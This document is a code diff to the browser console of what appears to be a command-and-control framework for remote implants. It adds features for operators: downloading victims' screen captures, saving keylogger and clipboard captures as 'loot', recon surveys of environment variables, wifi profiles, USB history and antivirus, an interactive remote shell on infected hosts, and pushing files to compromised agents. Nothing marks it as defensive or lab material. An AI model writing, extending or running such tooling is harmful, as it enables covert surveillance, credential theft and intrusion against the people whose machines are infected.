@@ -3259,7 +3259,7 @@ async function stTask(agentId, kind, args) {
     const d = (r && r.data) || {};
     const state = String(d.state || "").toLowerCase();
     if (state === "done" || state === "failed" || state === "dead" || state === "error")
-      return { tid, state: state || "done", code: d.code, text: stOutText(d), bytes: stOutBytes(d) };
+      return { tid, state: state || "done", code: d.code, text: stOutText(d), bytes: stOutBytes(d), err: d.err || "" };
     if (r && r.ok === false) throw new Error(r.error || "the result was refused");
     await stWait(650);
   }
@@ -3371,6 +3371,15 @@ function stImageUrl(bytes) {
   return null;
 }
 
+function stFrameExt(bytes) {
+  if (!bytes || !bytes.length) return "bin";
+  if (bytes[0] === 0x42 && bytes[1] === 0x4d) return "bmp";
+  if (bytes[0] === 0x89 && bytes[1] === 0x50) return "png";
+  if (bytes[0] === 0xff && bytes[1] === 0xd8) return "jpg";
+  if (bytes[0] === 0x47 && bytes[1] === 0x49) return "gif";
+  return "bin";
+}
+
 function stScreenPane(agentId) {
   const body = el("div", {});
   const img = el("img", { style: "max-width:100%;display:block;background:#000", alt: "beacon screen" });
@@ -3384,16 +3393,27 @@ function stScreenPane(agentId) {
   const st = { live: false, frames: 0, fails: 0, timer: null };
   const lootName = el("input", { placeholder: "loot name (blank = auto)" });
   const saveBtn = el("button", { class: "btn", onclick: () => { saveLoot(); } }, "save frame to loot");
+  const dlBtn = el("button", { class: "btn", onclick: () => { downloadFrame(); } }, "download frame");
+  function downloadFrame() {
+    if (!st.lastBytes || !st.lastBytes.length) {
+      status.textContent = "grab a frame first \u2014 nothing to download yet";
+      return;
+    }
+    const stamp = new Date().toISOString().replace(/[:.]/g, "-").slice(0, 19);
+    const name = "screen-" + String(agentId).slice(0, 8) + "-" + stamp + "." + stFrameExt(st.lastBytes);
+    const url = URL.createObjectURL(new Blob([st.lastBytes]));
+    const link = el("a", { href: url, download: name });
+    document.body.appendChild(link); link.click(); link.remove();
+    setTimeout(() => URL.revokeObjectURL(url), 4000);
+    status.textContent = "frame downloaded as " + name + " (" + stHuman(st.lastBytes.length) + ")";
+  }
   async function saveLoot() {
     if (!st.lastBytes || !st.lastBytes.length) {
       status.textContent = "grab a frame first \u2014 nothing to save yet";
       return;
     }
     const bytes = st.lastBytes;
-    const ext = bytes[0] === 0x42 && bytes[1] === 0x4d ? "bmp"
-      : bytes[0] === 0x89 && bytes[1] === 0x50 ? "png"
-      : bytes[0] === 0xff && bytes[1] === 0xd8 ? "jpg"
-      : bytes[0] === 0x47 && bytes[1] === 0x49 ? "gif" : "bin";
+    const ext = stFrameExt(bytes);
     const stamp = new Date().toISOString().replace(/[:.]/g, "-").slice(0, 19);
     const name = lootName.value.trim()
       || ("screen-" + String(agentId).slice(0, 8) + "-" + stamp + "." + ext);
@@ -3447,7 +3467,7 @@ function stScreenPane(agentId) {
     el("div", { class: "body" },
       el("div", { class: "row", style: "margin-bottom:8px" },
         el("button", { class: "btn", onclick: () => { grab(); } }, "grab one frame"),
-        liveBtn, iv, lootName, saveBtn, status),
+        liveBtn, iv, lootName, saveBtn, dlBtn, status),
       img,
       el("div", { class: "sub", style: "margin-top:6px" },
         "One screenshot task per frame; the cadence is bounded by the beacon's sleep. "
@@ -3515,6 +3535,7 @@ function stKeylogPane(agentId) {
   pathIn.value = "keylog.txt";
   const show = (label, text) => {
     out.style.display = "block";
+    lastCapture = text || "";
     out.textContent = label + "\n" + (text || "(nothing captured)");
   };
   const recordFile = async () => {
@@ -3531,6 +3552,7 @@ function stKeylogPane(agentId) {
     } catch (e) { status.textContent = "error: " + e.message; }
   };
   let streaming = false;
+  let lastCapture = "";
   const streamLive = async () => {
     if (streaming) {
       status.textContent = "already streaming; stop watching ends the watch";
@@ -3548,7 +3570,7 @@ function stKeylogPane(agentId) {
           args: { task_id: tid } } });
         const d = (r && r.data) || {};
         const text = stOutText(d);
-        if (text) out.textContent = text;
+        if (text) { out.textContent = text; lastCapture = text; }
         const state = String(d.state || "").toLowerCase();
         if (state === "done" || state === "failed" || state === "dead" || state === "error") {
           status.textContent = "stream ended (" + state + ") · task " + tid;
@@ -3570,7 +3592,8 @@ function stKeylogPane(agentId) {
         secs,
         el("button", { class: "btn", onclick: recordFile }, "record to file"),
         el("button", { class: "btn primary", onclick: () => { streamLive(); } }, "stream live"),
-        el("button", { class: "btn", onclick: () => { streaming = false; status.textContent = "watching stopped"; } }, "stop watching")),
+        el("button", { class: "btn", onclick: () => { streaming = false; status.textContent = "watching stopped"; } }, "stop watching"),
+        el("button", { class: "btn", onclick: () => { stSaveTextToLoot(agentId, "keylog", lastCapture, status); } }, "save capture to loot")),
       el("div", { class: "row", style: "margin-bottom:6px" },
         pathIn,
         el("span", { class: "sub" }, "file mode appends on the host; read back after the window")),
@@ -3639,8 +3662,168 @@ function stClipboardPane(agentId) {
         el("button", { class: "btn", onclick: () => act("poll") }, "poll now"),
         autoBtn,
         el("button", { class: "btn", onclick: () => { stopAuto(); act("stop"); } }, "stop watcher"),
-        el("button", { class: "btn", onclick: () => act("status") }, "status")),
+        el("button", { class: "btn", onclick: () => act("status") }, "status"),
+        el("button", { class: "btn", onclick: () => { stSaveTextToLoot(agentId, "clipboard", entries.join("\n\n"), status); } }, "save capture to loot")),
       status, log));
+}
+
+// Captures preserved as evidence, and the remaining senses.
+//
+// A keylog or clipboard capture is only useful if it survives the tab:
+// stSaveTextToLoot writes the drained text into the artifact store
+// whole, through the same catalogue `artifact` command the loot page
+// reads with.  The recon pane asks the implant's one-shot surveys and
+// draws the answers verbatim.  The shell session is the streaming one:
+// session.open starts a shell whose output arrives as partial chunks on
+// the open task, the session id travels in the meta of the first
+// task.output event (the console's /api/session-id waits for it
+// server-side, as the CLI does), input goes back through
+// session.input, and closing the session ends the open task with the
+// accumulated output still readable.
+
+async function stSaveTextToLoot(agentId, kindLabel, text, statusEl) {
+  if (!text || !String(text).trim()) {
+    statusEl.textContent = "nothing captured yet — save after a capture";
+    return;
+  }
+  const bytes = new TextEncoder().encode(String(text));
+  const stamp = new Date().toISOString().replace(/[:.]/g, "-").slice(0, 19);
+  const name = kindLabel + "-" + String(agentId).slice(0, 8) + "-" + stamp + ".txt";
+  statusEl.textContent = "saving capture to loot as " + name + "…";
+  try {
+    const r = await artCall("artifact.put",
+      { name, data: { base64: stB64(bytes), bytes: bytes.length }, eof: true });
+    if (r && r.ok === false) throw new Error(r.error || "the store refused it");
+    statusEl.textContent = "saved capture to loot as " + name + " (" + stHuman(bytes.length) + ")";
+  } catch (e) { statusEl.textContent = "save failed: " + e.message; }
+}
+
+function stReconPane(agentId) {
+  const out = el("pre", { class: "out", style: "display:none;max-height:340px;overflow:auto" });
+  const status = el("span", { class: "sub" }, "one-shot reports; nothing runs until asked");
+  const triagePath = el("input", { placeholder: "triage path (blank = host default)" });
+  const envFilter = el("input", { placeholder: "env filter (blank = all)" });
+  async function ask(kind, args, label) {
+    out.style.display = "block";
+    out.textContent = "asking " + label + "…";
+    try {
+      const r = await stTask(agentId, kind, args || {});
+      out.textContent = label + " · task " + r.tid + "\n" + (r.text || r.err || "(empty)");
+      status.textContent = label + " " + (r.text ? "done" : "failed (" + r.state + ")");
+    } catch (e) {
+      out.textContent = "error: " + e.message;
+      status.textContent = label + " failed";
+    }
+  }
+  const btn = (label, fn) => el("button", { class: "btn", onclick: fn }, label);
+  return panel("recon",
+    el("div", { class: "body" },
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        btn("triage", () => { const p = triagePath.value.trim(); ask("triage", p ? { path: p } : {}, "triage"); }),
+        triagePath,
+        btn("windows", () => ask("window.list", {}, "windows")),
+        btn("netinfo", () => ask("netinfo", {}, "netinfo"))),
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        btn("env", () => { const f = envFilter.value.trim(); ask("env", f ? { filter: f } : {}, "env"); }),
+        envFilter,
+        btn("wifi", () => ask("wifi.profiles", {}, "wifi profiles")),
+        btn("usb", () => ask("usb.history", {}, "usb history")),
+        btn("av", () => ask("av.survey", {}, "av survey"))),
+      status, out));
+}
+
+function stSessionPane(agentId) {
+  const out = el("pre", { class: "out", style: "display:none;max-height:280px;overflow:auto;white-space:pre-wrap" });
+  const status = el("span", { class: "sub" },
+    "a live shell on the host; whatever it prints streams here as it runs");
+  const cmdIn = el("input", { placeholder: "shell (blank = OS default)" });
+  const lineIn = el("input", { placeholder: "type a line, Enter sends" });
+  const st = { tid: null, sid: "", seen: 0, watching: false, timer: null };
+  function taskGet(tid) {
+    return api("/api/command", { body: { command: "result", rpc: "task.get",
+      args: { task_id: tid } } });
+  }
+  async function refreshOnce() {
+    const r = await taskGet(st.tid);
+    const d = (r && r.data) || {};
+    const text = stOutText(d);
+    if (text.length > st.seen) {
+      out.textContent += text.slice(st.seen);
+      st.seen = text.length;
+      out.scrollTop = out.scrollHeight;
+    }
+    const state = String(d.state || "").toLowerCase();
+    return ["done", "failed", "dead", "error"].includes(state) ? state : "";
+  }
+  async function refreshLoop() {
+    if (!st.watching) return;
+    let end = "";
+    try { end = await refreshOnce(); } catch (e) { /* a transient miss; the session is still there */ }
+    if (end) {
+      st.watching = false; st.sid = "";
+      status.textContent = "session ended (" + end + ")";
+      return;
+    }
+    if (st.watching) st.timer = setTimeout(refreshLoop, 1500);
+  }
+  async function open() {
+    if (st.sid || st.watching) { status.textContent = "a session is already open here"; return; }
+    st.watching = true;
+    out.style.display = "block"; out.textContent = "";
+    status.textContent = "opening…";
+    try {
+      const tid = await stRun(agentId, "session.open", { cmd: cmdIn.value.trim() });
+      st.tid = tid; st.seen = 0;
+      // The id rides the first task.output event's meta; the console
+      // waits for it server-side (bounded per call), so poll a few times.
+      let sid = "";
+      for (let i = 0; i < 5 && !sid; i++) {
+        const r = await api("/api/session-id?task=" + encodeURIComponent(tid) + "&wait=6");
+        sid = (r && r.session) || "";
+      }
+      if (!sid) {
+        st.watching = false;
+        const end = await refreshOnce().catch(() => "");
+        throw new Error("no session id arrived" + (end ? " (the open task " + end + ")" : "")
+          + " — the shell may have refused to start");
+      }
+      st.sid = sid;
+      status.textContent = "session " + sid + " open · task " + tid;
+      refreshLoop();
+    } catch (e) {
+      st.watching = false;
+      status.textContent = "error: " + e.message;
+    }
+  }
+  async function sendLine() {
+    if (!st.sid) { status.textContent = "no session open"; return; }
+    const line = lineIn.value;
+    const data = new TextEncoder().encode(line + "\n");
+    out.textContent += "❯ " + line + "\n";
+    lineIn.value = "";
+    try {
+      await stTask(agentId, "session.input",
+        { session: st.sid, data: { base64: stB64(data), bytes: data.length } });
+    } catch (e) { status.textContent = "send failed: " + e.message; }
+  }
+  lineIn.addEventListener("keydown", (ev) => { if (ev.key === "Enter") sendLine(); });
+  async function close() {
+    if (!st.sid) { status.textContent = "no session open"; return; }
+    try {
+      await stTask(agentId, "session.close", { session: st.sid });
+      status.textContent = "close sent — the final output lands in a moment";
+    } catch (e) { status.textContent = "error: " + e.message; }
+  }
+  return panel("interactive shell",
+    el("div", { class: "body" },
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        cmdIn,
+        el("button", { class: "btn primary", onclick: () => { open(); } }, "open session"),
+        el("button", { class: "btn", onclick: () => { close(); } }, "close session")),
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        lineIn,
+        el("button", { class: "btn", onclick: () => { sendLine(); } }, "send line")),
+      status, out));
 }
 
 // Loot: what the team server's artifact store holds.  Every send rides the
@@ -3722,6 +3905,39 @@ VIEWS.loot = (view) => areaPage(view, "Loot & artifacts",
         status.textContent = "saved " + stBase(a.name) + " (" + stHuman(bytes.length) + ")";
       } catch (e) { status.textContent = "error: " + e.message; }
     }
+    async function showPush(a) {
+      const sel = el("select", {});
+      const pathIn = el("input", { placeholder: "/tmp/" + a.name + " (blank = server default)" });
+      const pstatus = el("span", { class: "sub" }, "loading agents\u2026");
+      const head = el("div", { class: "panel", style: "margin-top:12px" },
+        el("h3", {}, "push " + a.name + " to a host"),
+        el("div", { class: "body" },
+          el("div", { class: "row" },
+            el("span", { class: "sub" }, "agent"), sel,
+            el("span", { class: "sub" }, "path"), pathIn,
+            el("button", { class: "btn primary", onclick: async () => {
+              const agent = sel.value;
+              if (!agent) { pstatus.textContent = "no agent selected"; return; }
+              pstatus.textContent = "pushing\u2026";
+              try {
+                const r = await artCall("artifact.push",
+                  { name: a.name, agent, path: pathIn.value.trim() });
+                if (r && r.ok === false) throw new Error(r.error || "the server refused the push");
+                pstatus.textContent = "push queued: " + JSON.stringify(r.data || {}).slice(0, 160);
+              } catch (e) { pstatus.textContent = "error: " + e.message; }
+            } }, "push it"),
+            pstatus)));
+      prev.replaceChildren(head);
+      try {
+        const r = await api("/api/command", { body: { command: "agents", rpc: "agents.list", args: {} } });
+        const fleet = ((r.data || {}).agents) || [];
+        sel.replaceChildren(...fleet.map((x) => {
+          const id = x.id || x.agent_id || "";
+          return el("option", { value: id }, id + " \u00b7 " + (x.host || x.hostname || "?"));
+        }));
+        pstatus.textContent = fleet.length ? "" : "no agents connected";
+      } catch (e) { pstatus.textContent = "agents: " + e.message; }
+    }
     function render() {
       box.replaceChildren();
       if (rows === null) return;
@@ -3736,6 +3952,7 @@ VIEWS.loot = (view) => areaPage(view, "Loot & artifacts",
         const view1 = el("button", { class: "btn", style: "padding:2px 8px", onclick: () => showOne(a) }, "view");
         const dl1 = el("button", { class: "btn", style: "padding:2px 8px", onclick: () => dl(a) }, "download");
         const vf = el("button", { class: "btn", style: "padding:2px 8px", onclick: () => verify(a.name) }, "verify");
+        const ps = el("button", { class: "btn", style: "padding:2px 8px", onclick: () => showPush(a) }, "push");
         const rm = el("button", { class: "btn danger", style: "padding:2px 8px", onclick: () => {
           confirmBox("artifact.remove · " + a.name,
             "Remove this from the store? The server's role check still applies. It will send:\n\n"
@@ -3750,7 +3967,7 @@ VIEWS.loot = (view) => areaPage(view, "Loot & artifacts",
           el("td", { class: "mono" }, stHuman(a.size || 0)),
           el("td", { class: "mono", title: a.sha256 || "" }, String(a.sha256 || "").slice(0, 12) + "…"),
           el("td", { class: "mono" }, a.created || "—"),
-          el("td", {}, el("div", { class: "row", style: "gap:6px" }, view1, dl1, vf, rm))));
+          el("td", {}, el("div", { class: "row", style: "gap:6px" }, view1, dl1, vf, ps, rm))));
       }
       const tbl = el("table", {},
         el("thead", {}, el("tr", {}, ["name", "size", "sha256", "created", ""].map((h) => el("th", {}, h)))),
@@ -4493,7 +4710,9 @@ VIEWS.agent = (view) => {
         stShellPane(agentId), stElogPane(agentId)),
       stRegistryPane(agentId),
       stKeylogPane(agentId),
-      stClipboardPane(agentId));
+      stClipboardPane(agentId),
+      stSessionPane(agentId),
+      stReconPane(agentId));
 
     const verbs = el("div", { class: "grid2", style: "margin-top:12px" },
       actionPanel("sleep", cmdForm("sleep", { rpc: "agents.sleep", prefill: { agent: agentId }, after: () => draw(agentId) })),
